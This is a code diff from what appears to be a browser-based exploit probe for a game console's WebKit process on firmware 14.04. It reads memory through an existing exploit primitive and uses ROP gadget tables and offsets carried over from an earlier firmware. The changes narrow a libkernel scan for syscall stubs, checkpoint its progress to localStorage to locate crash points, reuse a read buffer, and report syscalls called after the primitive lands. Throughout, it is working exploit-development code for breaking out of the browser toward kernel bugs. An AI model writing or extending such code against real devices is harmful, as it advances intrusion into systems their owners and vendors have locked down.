@@ -42,6 +42,15 @@ const outEl = document.getElementById("out");
 const stateEl = document.getElementById("state");
 const lines = [];
 
+/*
+    A scan that walks past a module's last mapping does not throw -- it takes
+    the whole web process down, and the report goes with it. So every few
+    chunks the scan writes its position to storage. The next load reads it and
+    says exactly how far the previous run got, which turns a crash into a
+    measurement instead of a dead end.
+*/
+const CHECKPOINT_KEY = "probe1404.scan";
+
 function say(s) {
   lines.push(String(s));
   if (lines.length > 900) lines.splice(0, lines.length - 900);
@@ -153,9 +162,16 @@ const WEBKIT_GADGETS = [
     readInto. The bulk path is the one that matters: readInto moves a whole
     carrier window (0x100 bytes) per aim, while an 8-byte loop would cost 32
     times as many round-trips through the primitive.
+
+    One buffer is reused for every call. The console's web process has a hard
+    memory ceiling and the primitive already spends most of it, so a fresh
+    Uint8Array per chunk is churn it cannot afford.
 */
+let blockBuf = null;
 function readBlock(p, addr, len) {
-  return p.readInto(new Uint8Array(len), addr, len);
+  if (!blockBuf || blockBuf.length < len) blockBuf = new Uint8Array(len);
+  const view = blockBuf.length === len ? blockBuf : blockBuf.subarray(0, len);
+  return p.readInto(view, addr, len);
 }
 
 function matches(p, at, pattern) {
@@ -487,17 +503,42 @@ async function main() {
       set of syscalls this process can reach directly -- which is the whole
       attack surface a kernel-bug hunt starts from.
 
-      The scan window is the one the offset table already trusts for this
-      purpose (k_scan_stage1). Reading past a module's last mapping is not a
-      throw, it is a dead web process, so the window is never widened here.
+      Window: the table's k_scan_stage1 is 0x40000, inherited from 13.52. On
+      14.04 that is too wide. A hardware run reported 298 stubs at the 0x30000
+      mark and then took the web process down with "not enough free system
+      memory" -- which is what reading past a module's last mapping looks like
+      from inside WebKit. 0x30000 is proven readable on this firmware and
+      already holds the whole syscall table, so it is the default.
+
+      ?scan=<hex> still widens it. That is a deliberate risk: if the mapping
+      really does end at 0x30000, a wider window costs another crash.
   */
+  const SCAN_SAFE = 0x30000;
   const scanLen = (function () {
     const q = parseInt(params.get("scan") || "", 16);
     if (q > 0 && q <= 0x100000) return q;
-    return off.k_scan_stage1 || 0x40000;
+    return SCAN_SAFE;
   })();
   say("[5] scanning " + hex(scanLen) + " of libkernel for syscall stubs");
-  say("    (override with ?scan=<hex> if the module is bigger or smaller)");
+
+  /* what the last run managed before it died, if it died in here */
+  try {
+    const prev = localStorage.getItem(CHECKPOINT_KEY);
+    if (prev) {
+      const c = JSON.parse(prev);
+      if (c && c.phase === "scan") {
+        say(
+          "    previous run died at offset " + hex(c.o) +
+            " with " + c.stubs + " stubs -- that is the mapping edge",
+        );
+      } else if (c && c.phase === "done") {
+        say("    previous run completed the scan (" + c.stubs + " stubs)");
+        say("    and died after it, so the crash was not the scan window");
+      }
+    }
+  } catch (e) {
+    /* no storage, or a corrupt entry -- not worth failing a run over */
+  }
 
   /*
       k__error is inherited from 13.52. If it moved, the derived base is off
@@ -509,8 +550,24 @@ async function main() {
     const found = new Map();
     const CHUNK = 0x1000;
     const REPORT_EVERY = 16; /* 0x10000 bytes */
+    const CHECKPOINT_EVERY = 4; /* 0x4000 bytes -- fine enough to pin the edge */
     for (let o = 0; o < len; o += CHUNK) {
       const n = Math.min(CHUNK, len - o);
+      if (o !== 0 && o % (CHUNK * CHECKPOINT_EVERY) === 0) {
+        try {
+          localStorage.setItem(
+            CHECKPOINT_KEY,
+            JSON.stringify({
+              phase: "scan",
+              base: base.toString(),
+              o: o,
+              stubs: found.size,
+            }),
+          );
+        } catch (e) {
+          /* storage unavailable -- the scan still runs, we just lose the edge */
+        }
+      }
       if (o !== 0 && o % (CHUNK * REPORT_EVERY) === 0) {
         say("    ... " + hex(o) + " / " + hex(len) + ", " + found.size + " stubs");
         await yieldToBrowser();
@@ -558,6 +615,16 @@ async function main() {
         common case -- the realigned base is right -- costs one scan, not two.
     */
     if (stubs.size >= 8) break;
+  }
+
+  /* the scan survived -- mark it so a later crash is not blamed on the window */
+  try {
+    localStorage.setItem(
+      CHECKPOINT_KEY,
+      JSON.stringify({ phase: "done", stubs: stubs.size }),
+    );
+  } catch (e) {
+    /* nothing to do */
   }
 
   libkernelBase = usedBase;
@@ -748,6 +815,13 @@ async function main() {
       "primitive landed, " + gadgetNote + ", " + syscallOk + " syscalls called, " +
         "apm " + (apmUnits > 0 ? "clones (" + apmUnits + "/8)" : "did not clone"),
     );
+  }
+
+  /* a clean run leaves nothing behind, including its breadcrumbs */
+  try {
+    localStorage.removeItem(CHECKPOINT_KEY);
+  } catch (e) {
+    /* nothing to do */
   }
 }
 
